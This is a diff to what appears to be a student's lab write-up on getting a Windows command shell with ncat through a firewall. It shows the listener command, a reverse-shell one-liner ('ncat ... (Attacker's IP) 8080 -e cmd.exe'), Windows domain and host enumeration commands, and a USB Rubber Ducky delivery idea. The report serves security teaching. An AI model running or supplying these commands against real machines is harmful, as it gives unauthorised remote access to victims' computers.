@@ -6,5 +6,12 @@ In this lab, we used ncat to obtain a command line shell of a partner's Windows 
 * **ncat -l 8080 -vv** : This is the first command an attacker would run when attempting to connect to a system protected by a firewall. It listens on the port that the host is supposed to connect on, and waits for the connection to form.
 * **ncat -vv (Attacker's IP) 8080 -e cmd.exe** : This is the command run from the victim's machine when attacked through a firewall. It could be sent via phishing or malware. It connects to the attacker's machine and allows access to command prompt, even though there is a firewall in place. This is due to the fact that most firewalls allow all outbound traffic.
 
+## Exfiltrating and Enumerating Data
+* **arp -a** : To collect information about the network and internal systems
+* **net users** : To list the local users
+* **net users /DOMAIN** : To list all users on the domain
+* **net view** : To view a list of hosts on the domain
+* **wmic os** : To view details about the OS of the host
+
 ## An Interesting Application
-In the spring and summer of 2022, when I was interning at InfoPathways, one of my projects was to configure a USB Rubber Ducky. This is a small device that looks like a USB flash drive, but contains a keyboard emulator. You write a script and execute it by plugging the Ducky in. This device could be used easily for this attack. You would simply create a script that would open cmd.exe, wait approximately 10 seconds to allow command prompt to load, and run the command **ncat -vv (Attacker's IP) 8080 -e cmd.exe**. The entire interaction would take maybe 30 seconds, and give the attacker access to the PC.
+In the spring and summer of 2022, when I was interning at InfoPathways, one of my projects was to configure a USB Rubber Ducky. This is a small device that looks like a USB flash drive, but contains a keyboard emulator. You write a script and execute it by plugging the Ducky in. This device could be used easily for this attack. You would simply create a script that opens cmd.exe, waits approximately 10 seconds to allow command prompt to load, and runs the command **ncat -vv (Attacker's IP) 8080 -e cmd.exe**. The entire interaction would take maybe 30 seconds, and give the attacker access to the PC.
